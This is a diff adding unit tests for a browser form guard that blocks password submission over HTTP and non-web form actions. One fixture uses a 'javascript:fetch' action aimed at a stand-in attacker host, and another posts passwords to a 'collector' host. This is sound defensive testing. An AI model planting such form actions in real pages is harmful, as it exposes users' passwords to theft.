@@ -83,3 +83,36 @@ test("bounded input rejects oversized link and form values", () => {
   assert.equal(guard.inspectLinkTarget("https://example.com/" + "x".repeat(5000), "https://example.com/").shouldWarn, false);
   assert.equal(guard.inspectFormSubmission({pageUrl:"x".repeat(5000),actionUrl:"https://example.com"}).shouldWarn,false);
 });
+
+test("blocks password submission to HTTP even when the source page is also HTTP", () => {
+  const result = guard.inspectFormSubmission({
+    pageUrl: "http://login.example/",
+    actionUrl: "http://collector.example/submit",
+    method: "post",
+    hasPassword: true
+  });
+  assert.equal(result.hardBlock, true);
+  assert.equal(result.reason, "insecure-password-submission");
+});
+
+test("detects unsafe form destinations independently of the page scheme", () => {
+  const result = guard.inspectFormSubmission({
+    pageUrl: "https://login.example/",
+    actionUrl: "javascript:fetch('https://attacker.example')",
+    method: "post",
+    hasPassword: true
+  });
+  assert.equal(result.hardBlock, true);
+  assert.equal(result.reason, "non-web-form-action");
+});
+
+test("does not block ordinary POST password forms to same-origin HTTPS", () => {
+  const result = guard.inspectFormSubmission({
+    pageUrl: "https://login.example/",
+    actionUrl: "/session",
+    method: "post",
+    hasPassword: true
+  });
+  assert.equal(result.shouldWarn, false);
+  assert.equal(result.hardBlock, false);
+});
